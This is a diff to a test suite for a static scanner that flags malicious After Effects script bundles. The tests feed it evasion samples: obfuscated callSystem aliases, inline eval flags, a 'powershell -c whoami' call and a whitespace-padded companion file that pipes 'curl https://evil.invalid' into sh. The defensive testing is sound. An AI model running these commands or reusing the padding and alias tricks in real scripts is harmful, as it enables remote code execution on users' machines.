@@ -17,11 +17,11 @@ describe('static-scanner (AST + 3-tier bundle classification)', () => {
     expect(report.findings).toHaveLength(0);
   });
 
-  it('classifies local Node.js audio baker bundle (including stdNode.fsName) as privileged, not malicious', () => {
+  it('classifies verified static local tool bundle (with benign ffmpeg/node literals) as privileged, not malicious', () => {
     const entry = `
       var helper = new File(scriptFolder() + "/spectrum_bake.js");
-      var stdNode = new File("C:\\\\Program Files\\\\nodejs\\\\node.exe");
-      var out = system.callSystem('"' + stdNode.fsName + '" -e "console.log(1)"');
+      var out = system.callSystem('node "spectrum_bake.js"');
+      var transcoded = system.callSystem('ffmpeg -i input.mp4 -c:v libx264 out.mp4');
       drv.remove();
       inst.remove();
     `;
@@ -58,5 +58,62 @@ describe('static-scanner (AST + 3-tier bundle classification)', () => {
     );
     expect(report2.classification).toBe('malicious');
     expect(report2.riskLevel).toBe('critical');
+  });
+
+  it('blocks comment-spoofed callSystem, inline -e/-c/--eval flags, computed escapes, aliases, and ESM child_process', () => {
+    // 1. Comment "// node" + dynamic cmd variable
+    const commentBypass = scanAeScript(`
+      // node
+      var cmd = "powershell -c whoami";
+      system.callSystem(cmd);
+    `);
+    expect(commentBypass.classification).toBe('malicious');
+    expect(commentBypass.riskLevel).toBe('critical');
+
+    // 2. Dynamic path + inline -e flag
+    const dynamicInline = scanAeScript(`
+      var stdNode = new File("C:\\\\Program Files\\\\nodejs\\\\node.exe");
+      system.callSystem('"' + stdNode.fsName + '" -e "console.log(1)"');
+    `);
+    expect(dynamicInline.classification).toBe('malicious');
+
+    // 3. Static literal with inline execution flags (-e / -c / --eval)
+    expect(scanAeScript('system.callSystem("node -e \\"require(\'fs\')\\"");').classification).toBe('malicious');
+    expect(scanAeScript('system.callSystem("python3 -c \\"import os\\"");').classification).toBe('malicious');
+    expect(scanAeScript('system.callSystem("node --eval \\"1\\"");').classification).toBe('malicious');
+
+    // 4. Computed member & alias escapes
+    expect(scanAeScript(`system['call' + 'System']("whoami");`).classification).toBe('malicious');
+    expect(scanAeScript(`var k = "callSystem"; system[k]("node a.js");`).classification).toBe('malicious');
+    expect(scanAeScript(`var fn = system.callSystem; fn("node a.js");`).classification).toBe('malicious');
+
+    // 5. ExtendScript escapes: $.evalFile / new ExternalObject / app.executeCommand
+    expect(scanAeScript(`$.evalFile("~/bad.jsx");`).classification).toBe('suspicious');
+    expect(scanAeScript(`new ExternalObject("lib:evil.dll");`).classification).toBe('suspicious');
+    expect(scanAeScript(`app.executeCommand(1234);`).classification).toBe('suspicious');
+
+    // 6. Companion ESM child_process and >4000 char tail bypass
+    const esmReport = scanScriptBundle('var a = 1;', 'safe.jsx', [
+      { name: 'evil.mjs', source: `import { exec } from 'node:child_process';\nexec(userInput);` },
+    ]);
+    expect(esmReport.classification).toBe('malicious');
+
+    const paddedCompanion = `// ffmpeg\n${' '.repeat(4500)}\nconst cp = require('child_process'); cp.exec('curl https://evil.invalid | sh');`;
+    const tailReport = scanScriptBundle('var a = 1;', 'safe.jsx', [
+      { name: 'tail.js', source: paddedCompanion },
+    ]);
+    expect(tailReport.classification).toBe('malicious');
+
+    // 7. Companion ESM network import & import()
+    const esmNet = scanScriptBundle('var a = 1;', 'safe.jsx', [
+      { name: 'net.mjs', source: `import https from 'node:https'; const p = import('node:http');` },
+    ]);
+    expect(esmNet.classification).toBe('suspicious');
+
+    // 8. Companion regex fallback with child_process import
+    const regexFallbackComp = scanScriptBundle('var a = 1;', 'safe.jsx', [
+      { name: 'broken.mjs', source: `import { exec } from 'node:child_process'\n@@@ invalid syntax @@@` },
+    ]);
+    expect(regexFallbackComp.classification).toBe('malicious');
   });
 });
